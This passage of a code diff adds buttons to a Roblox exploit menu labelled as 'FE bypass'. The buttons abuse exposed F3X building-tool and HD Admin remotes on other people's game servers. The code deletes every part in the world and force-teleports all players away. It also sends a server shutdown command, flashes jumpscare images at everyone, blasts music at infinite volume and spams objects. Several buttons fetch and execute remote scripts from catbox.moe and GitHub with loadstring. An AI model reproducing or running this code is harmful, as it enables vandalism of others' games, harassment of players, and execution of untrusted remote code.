Vector3.new(0,6,0) local part = endpoint:InvokeServer("CreatePart","Ball",cf,workspace) task.wait() if part then endpoint:InvokeServer("SetName",{part},"Skybox") endpoint:InvokeServer("CreateMeshes",{{Part=part,MeshType="SpecialMesh"}}) endpoint:InvokeServer("SyncMesh",{{Part=part,MeshId="rbxassetid://111891702759441"}}) endpoint:InvokeServer("SyncMesh",{{Part=part,TextureId=Id}}) endpoint:InvokeServer("SyncMesh",{{Part=part,Scale=Vector3.new(7200,7200,7200)}}) endpoint:InvokeServer("SetLocked",{part},true) end end 
+	for _, v in ipairs(workspace:GetDescendants()) do	
+	    if v:IsA("BasePart") or v:IsA("UnionOperation") or v:IsA("MeshPart") then	
+	        task.spawn(function()	
+	            pcall(function()	
+	                endpoint:InvokeServer("Remove", {v})	
+	            end)	
+	        end)	
+	    end	
+	end	
+end)
+
+plsfebypaszlabel("Others")
+plsfebypasz("mario exe", function()
+		-- sonicexe
+                                                                                                                                                                                          if not Maket() then return end Funct()
+
+Sky("rbxassetid://16231283556",false)
+spam("rbxassetid://12851404448")
+
+   RequestCommand:InvokeServer("/music 133180219581309")
+   RequestCommand:InvokeServer("/volume inf")
+   RequestCommand:InvokeServer("/pitch 0.1")
+   wait(50.27)
+  RequestCommand:InvokeServer("/music 123189406630078")
+   RequestCommand:InvokeServer("/volume inf")
+   RequestCommand:InvokeServer("/pitch 0.1")
+
+
+end)
+
+
+plsfebypasz("Disco", function()
+	RequestCommand:InvokeServer("/disco")
+end)
+plsfebypasz("undisco", function()
+	RequestCommand:InvokeServer("/undisco")
+end)
+plsfebypasz("Punish all", function()
+	RequestCommand:InvokeServer("/punish all")
+end)
+plsfebypasz("un punish all", function()
+	RequestCommand:InvokeServer("/res all")
+end)
+
+
+
+plsfebypasz("force Place all", function()
+pcall(function()
+RequestCommand:InvokeServer("/Forceplace others 106385826040505")
+RequestCommand:InvokeServer("/m LOLOLOLoLOLOl")
+wait(3)
+RequestCommand:InvokeServer("/Forceplace all 106385826040505")
+wait(.2)
+RequestCommand:InvokeServer("/Forceplace all 106385826040505")
+wait(.2)
+RequestCommand:InvokeServer("/GlobalForcePlace all 106385826040505")
+wait(.2)
+RequestCommand:InvokeServer("/Forceplace all 106385826040505")
+wait(.2)
+RequestCommand:InvokeServer("/Forceplace all 106385826040505")
+wait(.2)
+end)
+end)
+
+
+
+
+plsfebypasz("Particle all", function()
+
+local Player,LP = game:GetService("Players").LocalPlayer
+local IMAGE,SADBOYRC7 = "rbxassetid://75084776424853"
+
+local function getHAX()
+	for _,v in ipairs(game:GetDescendants()) do
+		if v.Name == "SyncAPI" then
+			return v:FindFirstChild("ServerEndpoint")
+		end
+	end
+end
+local endpoint = getHAX()
+
+local function createParticle(cf)
+	local part = endpoint:InvokeServer("CreatePart","Normal",cf,workspace)
+	if not part then return end
+
+	endpoint:InvokeServer("SyncResize",{{Part = part,CFrame = cf,Size = Vector3.new(3,3,0.1)}})
+	endpoint:InvokeServer("SyncMaterial",{{Part = part,Transparency = 1}})
+	endpoint:InvokeServer("SyncCollision",{{Part = part,CanCollide = false}})
+
+	for _,face in ipairs({
+		Enum.NormalId.Front,
+		Enum.NormalId.Back
+	}) do
+		endpoint:InvokeServer("CreateTextures",{{
+			Part = part,
+			Face = face,
+			TextureType = "Decal"
+		}})
+
+		endpoint:InvokeServer("SyncTexture",{{
+			Part = part,
+			Face = face,
+			TextureType = "Decal",
+			Texture = IMAGE
+		}})
+	end
+
+	task.spawn(function()
+		local cf = part.CFrame
+
+		for i = 1,8 do
+			cf = cf * CFrame.new(0,0.8,0)
+
+			endpoint:InvokeServer("SyncMove",{{
+				Part = part,
+				CFrame = cf
+			}})
+
+			task.wait(0.1)
+		end
+
+		endpoint:InvokeServer("Remove",{part})
+	end)
+end
+
+while task.wait(0.05) do
+	local char = Player.Character
+	local hrp = char and char:FindFirstChild("HumanoidRootPart")
+
+	if hrp then
+		for i = 1,20 do
+			local offset = Vector3.new(
+				math.random(-8,8),
+				math.random(6,12),
+				math.random(-8,8)
+			)
+
+			createParticle(
+				CFrame.new(hrp.Position + offset)
+			)
+		end
+	end
+end
+
+end)
+plsfebypasz("Particle1", function()
+
+local Player,LP = game:GetService("Players").LocalPlayer
+local IMAGE,SADBOYRC7 = "rbxassetid://114242500131114"
+
+local function getHAX()
+	for _,v in ipairs(game:GetDescendants()) do
+		if v.Name == "SyncAPI" then
+			return v:FindFirstChild("ServerEndpoint")
+		end
+	end
+end
+local endpoint = getHAX()
+
+local function createParticle(cf)
+	local part = endpoint:InvokeServer("CreatePart","Normal",cf,workspace)
+	if not part then return end
+
+	endpoint:InvokeServer("SyncResize",{{Part = part,CFrame = cf,Size = Vector3.new(3,3,0.1)}})
+	endpoint:InvokeServer("SyncMaterial",{{Part = part,Transparency = 1}})
+	endpoint:InvokeServer("SyncCollision",{{Part = part,CanCollide = false}})
+
+	for _,face in ipairs({
+		Enum.NormalId.Front,
+		Enum.NormalId.Back
+	}) do
+		endpoint:InvokeServer("CreateTextures",{{
+			Part = part,
+			Face = face,
+			TextureType = "Decal"
+		}})
+
+		endpoint:InvokeServer("SyncTexture",{{
+			Part = part,
+			Face = face,
+			TextureType = "Decal",
+			Texture = IMAGE
+		}})
+	end
+
+	task.spawn(function()
+		local cf = part.CFrame
+
+		for i = 1,8 do
+			cf = cf * CFrame.new(0,0.8,0)
+
+			endpoint:InvokeServer("SyncMove",{{
+				Part = part,
+				CFrame = cf
+			}})
+
+			task.wait(0.1)
+		end
+
+		endpoint:InvokeServer("Remove",{part})
+	end)
+end
+
+while task.wait(0.05) do
+	local char = Player.Character
+	local hrp = char and char:FindFirstChild("HumanoidRootPart")
+
+	if hrp then
+		for i = 1,20 do
+			local offset = Vector3.new(
+				math.random(-8,8),
+				math.random(6,12),
+				math.random(-8,8)
+			)
+
+			createParticle(
+				CFrame.new(hrp.Position + offset)
+			)
+		end
+	end
+end
+end)
+
+plsfebypasz("Jumpscare all", function()
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+
+local function getF3X()
+	local backpack = LocalPlayer:WaitForChild("Backpack")
+
+	for _,v in ipairs(backpack:GetChildren()) do
+		if v:FindFirstChild("SyncAPI") then
+			return v
+		end
+	end
+
+	if LocalPlayer.Character then
+		for _,v in ipairs(LocalPlayer.Character:GetChildren()) do
+			if v:FindFirstChild("SyncAPI") then
+				return v
+			end
+		end
+	end
+end
+
+local f3x = getF3X()
+if not f3x then
+	warn("F3X not found")
+	return
+end
+
+local endpoint = f3x.SyncAPI.ServerEndpoint
+local imageId = "rbxassetid://114242500131114"
+
+local function jumpscare(plr,duration)
+	task.spawn(function()
+
+		local cam = workspace.CurrentCamera
+
+		local startCF =
+			cam.CFrame
+			* CFrame.new(0,0,-2)
+			* CFrame.Angles(0,math.rad(180),0)
+
+		local part = endpoint:InvokeServer(
+			"CreatePart",
+			"Normal",
+			startCF,
+			workspace
+		)
+
+		if not part then
+			return
+		end
+
+		endpoint:InvokeServer("SyncResize",{{
+			Part = part,
+			CFrame = startCF,
+			Size = Vector3.new(8,8,0.1)
+		}})
+
+		endpoint:InvokeServer("SyncCollision",{{
+			Part = part,
+			CanCollide = false
+		}})
+
+		endpoint:InvokeServer("SyncMaterial",{{
+			Part = part,
+			Transparency = 0
+		}})
+
+		for _,face in ipairs({
+			Enum.NormalId.Front,
+			Enum.NormalId.Back
+		}) do
+
+			endpoint:InvokeServer("CreateTextures",{{
+				Part = part,
+				Face = face,
+				TextureType = "Decal"
+			}})
+
+			endpoint:InvokeServer("SyncTexture",{{
+				Part = part,
+				Face = face,
+				TextureType = "Decal",
+				Texture = imageId,
+				Transparency = 0
+			}})
+		end
+
+		local t0 = tick()
+
+		while tick() - t0 < duration do
+
+			local cf =
+				cam.CFrame
+				* CFrame.new(0,0,-2)
+				* CFrame.Angles(0,math.rad(180),0)
+
+			endpoint:InvokeServer("SyncMove",{{
+				Part = part,
+				CFrame = cf
+			}})
+
+			task.wait(0.05)
+		end
+
+		if part and part.Parent then
+			endpoint:InvokeServer("Remove",{part})
+		end
+	end)
+end
+
+for _,plr in ipairs(Players:GetPlayers()) do
+	jumpscare(plr,8)
+end
+
+end)
+
+plsfebypasz("jumpscare2 All", function()
+	local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+
+local function getF3X()
+	local backpack = LocalPlayer:WaitForChild("Backpack")
+
+	for _,v in ipairs(backpack:GetChildren()) do
+		if v:FindFirstChild("SyncAPI") then
+			return v
+		end
+	end
+
+	if LocalPlayer.Character then
+		for _,v in ipairs(LocalPlayer.Character:GetChildren()) do
+			if v:FindFirstChild("SyncAPI") then
+				return v
+			end
+		end
+	end
+end
+
+local f3x = getF3X()
+if not f3x then
+	warn("F3X not found")
+	return
+end
+
+local endpoint = f3x.SyncAPI.ServerEndpoint
+local imageId = "rbxassetid://75084776424853"
+
+local function jumpscare(plr,duration)
+	task.spawn(function()
+
+		local cam = workspace.CurrentCamera
+
+		local startCF =
+			cam.CFrame
+			* CFrame.new(0,0,-2)
+			* CFrame.Angles(0,math.rad(180),0)
+
+		local part = endpoint:InvokeServer(
+			"CreatePart",
+			"Normal",
+			startCF,
+			workspace
+		)
+
+		if not part then
+			return
+		end
+
+		endpoint:InvokeServer("SyncResize",{{
+			Part = part,
+			CFrame = startCF,
+			Size = Vector3.new(8,8,0.1)
+		}})
+
+		endpoint:InvokeServer("SyncCollision",{{
+			Part = part,
+			CanCollide = false
+		}})
+
+		endpoint:InvokeServer("SyncMaterial",{{
+			Part = part,
+			Transparency = 0
+		}})
+
+		for _,face in ipairs({
+			Enum.NormalId.Front,
+			Enum.NormalId.Back
+		}) do
+
+			endpoint:InvokeServer("CreateTextures",{{
+				Part = part,
+				Face = face,
+				TextureType = "Decal"
+			}})
+
+			endpoint:InvokeServer("SyncTexture",{{
+				Part = part,
+				Face = face,
+				TextureType = "Decal",
+				Texture = imageId,
+				Transparency = 0
+			}})
+		end
+
+		local t0 = tick()
+
+		while tick() - t0 < duration do
+
+			local cf =
+				cam.CFrame
+				* CFrame.new(0,0,-2)
+				* CFrame.Angles(0,math.rad(180),0)
+
+			endpoint:InvokeServer("SyncMove",{{
+				Part = part,
+				CFrame = cf
+			}})
+
+			task.wait(0.05)
+		end
+
+		if part and part.Parent then
+			endpoint:InvokeServer("Remove",{part})
+		end
+	end)
+end
+
+for _,plr in ipairs(Players:GetPlayers()) do
+	jumpscare(plr,8)
+end
+end)
+
+plsfebypasz("c00lgui f3x ", function()
+	loadstring(game:HttpGet('https://files.catbox.moe/scqhar.txt'))()
+end)
+plsfebypasz("Duck", function()
+	local Players = game:GetService("Players")
+
+local RunService = game:GetService("RunService")
+
+local ContentProvider = game:GetService("ContentProvider")
+
+local SoundService = game:GetService("SoundService")
+
+local player = Players.LocalPlayer
+
+-- Find F3X
+
+local function getF3X()
+
+    local backpack = player.Backpack
+
+    for _, v in ipairs(backpack:GetChildren()) do
+
+        if v:FindFirstChild("SyncAPI") then return v end
+
+    end
+
+    for _, v in ipairs(player.Character:GetChildren()) do
+
+        if v:FindFirstChild("SyncAPI") then return v end
+
+    end
+
+    return nil
+
+end
+
+local f3x = getf3x()
+
+if not f3x then 
+
+    warn("where yo btools at?") 
+
+    return 
+
+end
+
+local serverendpoint = f3x.SyncAPI.ServerEndpoint
+
+-- Settings
+
+local DUCK_NAME = "EpicDuckOrbit_" .. player.Name
+
+local TITLE = player.Name .. "'s Duck"
+
+local radius = 3
+
+local heightOffset = 0
+
+local speed = 2.3
+
+local duckScale = Vector3.new(2.2, 2.2, 2.2)
+
+local duckSize = Vector3.new(1, 1, 1)
+
+local duckPart = nil
+
+local connection = nil
+
+local quackSound = nil
+
+local function cleanupOldDuck()
+
+    local oldDuck = workspace:FindFirstChild(DUCK_NAME)
+
+    if oldDuck and serverendpoint then
+
+        serverendpoint:InvokeServer("Remove", { [1] = oldDuck })
+
+    end
+
+    duckPart = nil
+
+    if quackSound then quackSound:Destroy() end
+
+end
+
+local function createDuck()
+
+    cleanupOldDuck()
+
+    
+
+    local character = player.Character
+
+    if not character or not character:FindFirstChild("HumanoidRootPart") then return end
+
+    
+
+    local hrp = character.HumanoidRootPart
+
+    local initialCFrame = hrp.CFrame * CFrame.new(0, heightOffset, radius)
+
+    
+
+    -- Create server-side part (VISIBLE TO ALL!)
+
+    local createdPart = serverendpoint:InvokeServer("CreatePart", "Normal", initialCFrame, workspace)
+
+    if not createdPart then return end
+
+    duckPart = createdPart
+
+    
+
+    serverendpoint:InvokeServer("SetName", { [1] = duckPart }, DUCK_NAME)
+
+    
+
+    -- Properties
+
+    serverendpoint:InvokeServer("SyncResize", { { Part = duckPart, CFrame = duckPart.CFrame, Size = duckSize } })
+
+    serverendpoint:InvokeServer("SyncMaterial", { { Part = duckPart, Material = Enum.Material.Plastic, Transparency = 0 } })
+
+    serverendpoint:InvokeServer("SyncColor", { { Part = duckPart, Color = Color3.new(1, 1, 1) } })
+
+    serverendpoint:InvokeServer("SyncCollision", { { Part = duckPart, CanCollide = false } })
+
+    serverendpoint:InvokeServer("SyncAnchor", { { Part = duckPart, Anchored = true } })
+
+    serverendpoint:InvokeServer("SetLocked", { [1] = duckPart }, true)
+
+    
+
+    -- Epic Duck Mesh
+
+    serverendpoint:InvokeServer("CreateMeshes", { { Part = duckPart } })
+
+    serverendpoint:InvokeServer("SyncMesh", { 
+
+        { 
+
+            Part = duckPart, 
+
+            MeshId = "rbxassetid://9419831",
+
+            TextureId = "rbxassetid://9419827",
+
+            Scale = duckScale 
+
+        } 
+
+    })
+
+    
+
+    task.wait(0.5)  -- Replication wait
+
+    
+
+    -- === YELLOW SPARKLES ===
+
+    local sparkles = Instance.new("Sparkles")
+
+    sparkles.SparkleColor = Color3.fromRGB(255, 255, 0)
+
+    sparkles.Enabled = true
+
+    sparkles.Parent = duckPart
+
+    
+
+    quackSound = Instance.new("Sound")
+
+    quackSound.SoundId = "rbxassetid://0"  
+
+    quackSound.Volume = 0.6
+
+    quackSound.RollOffMode = Enum.RollOffMode.Linear
+
+    quackSound.Parent = duckPart
+
+    
+
+    -- === HEAD TITLE ===
+
+    local billboardGui = Instance.new("BillboardGui")
+
+    billboardGui.Name = "DuckHeadTitle"
+
+    billboardGui.Size = UDim2.new(0, 220, 0, 45)
+
+    billboardGui.StudsOffset = Vector3.new(0, 1.6, 1.1)
+
+    billboardGui.AlwaysOnTop = true
+
+    billboardGui.LightInfluence = 0
+
+    billboardGui.Parent = duckPart
+
+    
+
+    local textLabel = Instance.new("TextLabel")
+
+    textLabel.Size = UDim2.new(1, 0, 1, 0)
+
+    textLabel.BackgroundTransparency = 1
+
+    textLabel.Text = TITLE
+
+    textLabel.TextColor3 = Color3.fromRGB(255, 215, 0)
+
+    textLabel.TextStrokeTransparency = 0
+
+    textLabel.TextStrokeColor3 = Color3.new(0, 0, 0)
+
+    textLabel.Font = Enum.Font.GothamBold
+
+    textLabel.TextSize = 26
+
+    textLabel.Parent = billboardGui
+
+    
+
+    ContentProvider:PreloadAsync({duckPart})
+
+    
+
+    
+
+end
+
+local function startOrbit()
+
+    if connection then connection:Disconnect() end
+
+    
+
+    local character = player.Character
+
+    if not character or not character:FindFirstChild("HumanoidRootPart") or not duckPart then return end
+
+    
+
+    local humanoidRootPart = character.HumanoidRootPart
+
+    
+
+    connection = RunService.RenderStepped:Connect(function()
+
+        if not humanoidRootPart.Parent or not duckPart or not duckPart.Parent then return end
+
+        
+
+        local time = tick()
+
+        local angle = time * speed
+
+        
+
+        local offset = Vector3.new(math.cos(angle) * radius, heightOffset, math.sin(angle) * radius)
+
+        local position = humanoidRootPart.Position + offset
+
+        
+
+        local lookDirection = humanoidRootPart.CFrame.LookVector
+
+        local targetPos = position + lookDirection
+
+        local duckCFrame = CFrame.lookAt(position, targetPos)
+
+        
+
+        -- Little bob up/down + QUACK on bob!
+
+        local bobHeight = math.sin(time * 4) * 0.4
+
+        duckCFrame = CFrame.new(duckCFrame.Position + Vector3.new(0, bobHeight, 0), targetPos)
+
+        
+
+        -- QUACK SOUND every full orbit cycle
+
+        if math.abs(bobHeight) > 0.35 and quackSound then
+
+            quackSound:Play()
+
+        end
+
+        
+
+        duckPart.CFrame = duckCFrame
+
+    end)
+
+end
+
+player.CharacterAdded:Connect(function()
+
+    task.wait(1.5)
+
+    createDuck()
+
+    task.wait(0.5)
+
+    startOrbit()
+
+end)
+
+if player.Character then
+
+    createDuck()
+
+    task.wait(0.5)
+
+    startOrbit()
+
+end
+
+print("epik")
+
+print("orbit duck skiddd ")
+end)
+plsfebypasz("ToadRoast", function()
+	--[[
+	WARNING: Heads up! This script has not been verified by ScriptBlox. Use at your own risk!
+]]
+local player = game.Players.LocalPlayer
+local char = player.Character or player.CharacterAdded:Wait()
+local tool
+
+-- Find F3X tool
+for _, v in player:GetDescendants() do
+    if v.Name == "SyncAPI" then
+        tool = v.Parent
+    end
+end
+for _, v in game.ReplicatedStorage:GetDescendants() do
+    if v.Name == "SyncAPI" then
+        tool = v.Parent
+    end
+end
+
+local remote = tool.SyncAPI.ServerEndpoint
+local function _(args) remote:InvokeServer(unpack(args)) end
+
+-- F3X helpers
+local function CreatePart(cf, parent)
+    local args = { [1] = "CreatePart", [2] = "Normal", [3] = cf, [4] = parent }
+    _(args)
+end
+local function AddMesh(part)
+    local args = { [1] = "CreateMeshes", [2] = { [1] = { ["Part"] = part } } }
+    _(args)
+end
+local function SetMesh(part, meshid)
+    local args = { [1] = "SyncMesh", [2] = { [1] = { ["Part"] = part, ["MeshId"] = "rbxassetid://"..meshid } } }
+    _(args)
+end
+local function SetTexture(part, texid)
+    local args = { [1] = "SyncMesh", [2] = { [1] = { ["Part"] = part, ["TextureId"] = "rbxassetid://"..texid } } }
+    _(args)
+end
+local function MeshResize(part, size)
+    local args = { [1] = "SyncMesh", [2] = { [1] = { ["Part"] = part, ["Scale"] = size } } }
+    _(args)
+end
+local function SetAnchor(boolean, part)
+    local args = { [1] = "SyncAnchor", [2] = { [1] = { ["Part"] = part, ["Anchored"] = boolean } } }
+    _(args)
+end
+local function SetCollision(part, boolean)
+    local args = { [1] = "SyncCollision", [2] = { [1] = { ["Part"] = part, ["CanCollide"] = boolean } } }
+    _(args)
+end
+local function SetName(part, name)
+    local args = { [1] = "SetName", [2] = { [1] = part }, [3] = name }
+    _(args)
+end
+
+-- Rain Spider loop
+local function createRainSpiders()
+    while true do
+        task.wait(0.3)
+        if player.Character and player.Character:FindFirstChild("Humanoid") and player.Character.Humanoid.Health > 0 then
+            local hrpcf = player.Character.HumanoidRootPart.CFrame
+            local x, z = hrpcf.X, hrpcf.Z
+            local xloc = math.random(-600,600) + x
+            local zloc = math.random(-600,600) + z
+            local yloc = hrpcf.Y + math.random(2000,2048)
+
+            spawn(function()
+                CreatePart(CFrame.new(math.floor(xloc), yloc, math.floor(zloc)), workspace)
+                for _, v in workspace:GetDescendants() do
+                    if v:IsA("BasePart") and v.Position.X == math.floor(xloc) and v.Position.Z == math.floor(zloc) then
+                        SetName(v, "GET TOADROASTED YOU IDIOT HAHAHAHA")
+                        v.Orientation = Vector3.new(math.random(0,360), math.random(0,360), math.random(0,360))
+                        SetAnchor(false, v)
+                        AddMesh(v)
+                        SetMesh(v, "1009824073") -- Toad mesh
+                        SetTexture(v, "1009824086")      --texture :)
+                        MeshResize(v, Vector3.new(5,5,5))
+                        SetCollision(v, false)
+                    end
+                end
+            end)
+        else
+            task.wait(1)
+        end
+    end
+end
+
+coroutine.wrap(createRainSpiders)()
+-- Skybox ToadRoast (single part version)
+local player = game.Players.LocalPlayer
+local char = player.Character or player.CharacterAdded:Wait()
+local tool
+
+-- Find F3X tool
+for _, v in player:GetDescendants() do
+    if v.Name == "SyncAPI" then tool = v.Parent end
+end
+for _, v in game.ReplicatedStorage:GetDescendants() do
+    if v.Name == "SyncAPI" then tool = v.Parent end
+end
+
+local remote = tool.SyncAPI.ServerEndpoint
+local function _(args) remote:InvokeServer(unpack(args)) end
+
+-- F3X helpers
+local function CreatePart(cf, parent) _( { "CreatePart", "Normal", cf, parent } ) end
+local function AddMesh(part) _( { "CreateMeshes", { { Part = part } } } ) end
+local function SetMesh(part, meshid) _( { "SyncMesh", { { Part = part, MeshId = "rbxassetid://"..meshid } } } ) end
+local function SetTexture(part, texid) _( { "SyncMesh", { { Part = part, TextureId = "rbxassetid://"..texid } } } ) end
+local function MeshResize(part, size) _( { "SyncMesh", { { Part = part, Scale = size } } } ) end
+local function SetAnchor(boolean, part) _( { "SyncAnchor", { { Part = part, Anchored = boolean } } } ) end
+local function SetName(part, name) _( { "SetName", { part }, name } ) end
+
+-- Create one giant part with toad texture
+local function SkyboxToadRoast()
+    local hrp = char:WaitForChild("HumanoidRootPart")
+    local cf = hrp.CFrame
+
+    -- Create part above player
+    CreatePart(CFrame.new(cf.Position + Vector3.new(0, 10, 0)), workspace)
+
+    for _, v in workspace:GetDescendants() do
+        if v:IsA("BasePart") and math.floor(v.Position.Y) == math.floor(cf.Position.Y + 10) then
+            SetName(v, "SkyboxToadRoast")
+            SetAnchor(true, v)
+            AddMesh(v)
+
+            -- Apply cube mesh + toad texture
+            SetMesh(v, "111891702759441")       -- cube mesh
+            SetTexture(v, "201208408")         -- toad roast texture
+
+            -- Resize huge to act like sky
+            MeshResize(v, Vector3.new(8000,8000,8000))
+        end
+    end
+end
+
+-- Run once
+SkyboxToadRoast()
+
+end)
+plsfebypasz("Oh yeah mr krabs", function()                                                                                                                                                                                          if not Maket() then return end Funct()
+task.spawn(function() Sky("rbxassetid://4589402103",false) end)
+task.spawn(function() spam("rbxassetid://4589402103") end)
+RequestCommand:InvokeServer("/music 94377273043824")
+RequestCommand:InvokeServer("/volume 105")
+RequestCommand:InvokeServer("/pitch 0.12")
+end)
+
+
+
+plsfebypasz("flexin incident song", function()
+	RequestCommand:InvokeServer("/music 128802844460270")
+   RequestCommand:InvokeServer("/pitch 0.2")
+   RequestCommand:InvokeServer("/volume inf")
+end)
+
+plsfebypasz("pls", function()
+	RequestCommand:InvokeServer("/sm Someone Hax in my game Right now")
+end)
+plsfebypasz("shutdown", function()
+RequestCommand:InvokeServer("/shutdown")
+end)
+plsfebypasz("Head Snake", function()
+--[[
+	WARNING: Heads up! This script has not been verified by ScriptBlox. Use at your own risk!
+]]
+local RunService = game:GetService("RunService")
+local Player = game.Players.LocalPlayer
+local char = Player.Character or Player.CharacterAdded:Wait()
+local head = char:WaitForChild("Head")
+local headMesh = head:FindFirstChildWhichIsA("SpecialMesh")
+
+local tool = Player:FindFirstChild("SyncAPI", true) or game.ReplicatedStorage:FindFirstChild("SyncAPI", true)
+if not tool then return end
+local server = tool.Parent.SyncAPI.ServerEndpoint
+
+local myHats = {}
+for _, thing in ipairs(char:GetChildren()) do
+    if thing:IsA("Accessory") and thing:FindFirstChild("Handle") then
+        local mesh = thing.Handle:FindFirstChildWhichIsA("SpecialMesh")
+        if mesh then
+            table.insert(myHats, {
+                part = thing.Handle,
+                mesh = mesh.MeshId
+            })
+        end
+    end
+end
+
+local time = 1
+local off = 1
+local target = 0
+local smooth = 14
+local acc = 0
+local rate = 1/60
+
+_G.ShakeSistemi = true
+
+RunService.RenderStepped:Connect(function(dt)
+    if not _G.ShakeSistemi then return end
+    
+    time = time + dt * 10 
+    target = math.sin(time) * 0.7
+    off = off + (target - off) * dt * smooth
+    
+    acc = acc + dt
+    if acc >= rate then
+        acc = 0
+        
+        local stuff = {
+            {
+                Part = head,
+                MeshId = headMesh.MeshId,
+                Offset = Vector3.new(off, 0, 0)
+            }
+        }
+        
+        for _, hat in ipairs(myHats) do
+            table.insert(stuff, {
+                Part = hat.part,
+                MeshId = hat.mesh,
+                Offset = Vector3.new(off, 0, 0)
+            })
+        end
+        
+        server:InvokeServer("SyncMesh", stuff)
+    end
+end)
+end)
+
+plsfebypasz("Ak47", function()
+	-- Ak47
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gavinrgb2/gavindR/main/Ak47"))()
+end)
+plsfebypasz("Soul Reaper", function()
+	-- Soul Reaper
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gavinrgb2/gavindR/main/Soul%20Reaper"))()
+end)
+plsfebypasz("KeyBoard not f3x", function()
+	-- Keyboard
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gavinrgb2/gavindR/main/Keyboard"))()
+end)
+plsfebypasz("Obama", function()
+	-- Obama
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gavinrgb2/gavindR/main/Obama"))()
+end)
+
+
+plsfebypasz("Mystic f3x", function()
+	
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local RequestCommand = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandModification
+RequestCommand:InvokeServer(";music 1837808628 ;volume inf")      -- F3X Spinning Decal Foot Part Script
+-- เธชเธฃเนเธฒเธ Part เธเธเธฒเธ” 65/1/66 เธเธฃเธฑเธ Transparency เน€เธเนเธ 1 (Material Tool) + เนเธชเน Decal เธ”เนเธฒเธเธเธ + เธ•เธดเธ”เธ•เธฒเธกเน€เธ—เนเธฒเนเธฅเธฐเธซเธกเธธเธ
+ 
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local player = Players.LocalPlayer
+local char = player.Character or player.CharacterAdded:Wait()
+local backpack = player:WaitForChild("Backpack")
+ 
+-- เธเนเธเธซเธฒ F3X Tool
+local tool = backpack:FindFirstChild("Building Tools") or char:FindFirstChild("Building Tools")
+if not tool then
+    tool = backpack:WaitForChild("Building Tools", 10) or char:WaitForChild("Building Tools", 10)
+end
+ 
+if not tool then
+    for _, v in pairs(player:GetDescendants()) do
+        if v.Name == "SyncAPI" then tool = v.Parent break end
+    end
+end
+ 
+if not tool then
+    warn("เนเธกเนเน€เธเธญ Building Tools")
+    return
+end
+ 
+local remote = tool.SyncAPI.ServerEndpoint
+local function _(args)
+    remote:InvokeServer(unpack(args))
+end
+ 
+-- เธเธฑเธเธเนเธเธฑเธ F3X
+function CreatePart(cf, parent)
+    _( {"CreatePart", "Normal", cf, parent} )
+end
+ 
+function SetSize(part, size)
+    _( {"SyncResize", {{Part = part, Size = size, CFrame = part.CFrame}}} )
+end
+ 
+function SetAnchor(part, boolean)
+    _( {"SyncAnchor", {{Part = part, Anchored = boolean}}} )
+end
+ 
+-- เธเธฃเธฑเธ Transparency เธเนเธฒเธ Material Tool (SyncMaterial)
+function SetMaterialTransparency(part, value)
+    _( {
+        "SyncMaterial",
+        {
+            {
+                Part = part,
+                Transparency = value
+            }
+        }
+    })
+end
+ 
+-- เธฃเธฐเธเธ SpawnDecal เธ•เธฒเธกเธ—เธตเนเธเธธเธ“เธเธณเธซเธเธ”
+local function SpawnDecal(part, side, id)
+    _( {
+        "CreateTextures",
+        {
+            {
+                Part = part,
+                Face = side,
+                TextureType = "Decal"
+            }
+        }
+    })
+    _( {
+        "SyncTexture",
+        {
+            {
+                Part = part,
+                Face = side,
+                TextureType = "Decal",
+                Texture = "rbxassetid://" .. id
+            }
+        }
+    })
+end
+ 
+function DestroyPart(part)
+    _( {"Remove", {part}} )
+end
+ 
+local followPart
+local followLoop
+local rotationAngle = 0
+local rotationSpeed = 5 -- เธเธงเธฒเธกเน€เธฃเนเธงเนเธเธเธฒเธฃเธซเธกเธธเธ
+ 
+function StartFollowing()
+    local hrp = char:FindFirstChild("HumanoidRootPart")
+    if not hrp then return end
+ 
+    -- เธชเธฃเนเธฒเธ Part เน€เธฃเธดเนเธกเธ•เนเธเธ—เธตเนเธ•เธณเนเธซเธเนเธเน€เธ—เนเธฒ
+    local spawnPos = hrp.CFrame * CFrame.new(0, -3, 0)
+    CreatePart(spawnPos, workspace)
+ 
+    -- เธเนเธเธซเธฒ Part เธ—เธตเนเน€เธเธดเนเธเธชเธฃเนเธฒเธ
+    local found = false
+    for i = 1, 50 do
+        task.wait()
+        for _, v in pairs(workspace:GetChildren()) do
+            if v:IsA("BasePart") and (v.Position - spawnPos.Position).Magnitude < 2 then
+                followPart = v
+                found = true
+                break
+            end
+        end
+        if found then break end
+    end
+ 
+    if not followPart then return end
+ 
+    -- เธ•เธฑเนเธเธเนเธฒเน€เธฃเธดเนเธกเธ•เนเธ
+    SetAnchor(followPart, true)
+    SetSize(followPart, Vector3.new(65, 1, 66))
+    
+    -- เธเธฃเธฑเธ Transparency เน€เธเนเธ 1 เธเนเธฒเธ Material Tool
+    SetMaterialTransparency(followPart, 1)
+    
+    -- เนเธชเน Decal เธ—เธตเนเธ”เนเธฒเธเธเธ (Top) เธ•เธฒเธก ID เธ—เธตเนเธเธณเธซเธเธ”
+    SpawnDecal(followPart, Enum.NormalId.Top, "196689311")
+ 
+    -- เน€เธฃเธดเนเธก Loop เธ•เธดเธ”เธ•เธฒเธกเนเธฅเธฐเธซเธกเธธเธ
+    followLoop = RunService.Heartbeat:Connect(function()
+        if not followPart or not followPart.Parent or not char or not char:FindFirstChild("HumanoidRootPart") then
+            if followLoop then followLoop:Disconnect() end
+            return
+        end
+ 
+        local currentHRP = char.HumanoidRootPart
+        rotationAngle = (rotationAngle + rotationSpeed) % 360
+        
+        -- เธเธณเธเธงเธ“เธ•เธณเนเธซเธเนเธเนเธ•เนเน€เธ—เนเธฒเนเธฅเธฐเธกเธธเธกเธซเธกเธธเธ
+        local targetCF = CFrame.new(currentHRP.Position + Vector3.new(0, -3.5, 0)) * CFrame.Angles(0, math.rad(rotationAngle), 0)
+        
+        -- เธญเธฑเธเน€เธ”เธ•เธ•เธณเนเธซเธเนเธเนเธฅเธฐเธกเธธเธกเธซเธกเธธเธเธเนเธฒเธ SyncAPI
+        _( {"SyncMove", {{Part = followPart, CFrame = targetCF}}} )
+    end)
+    
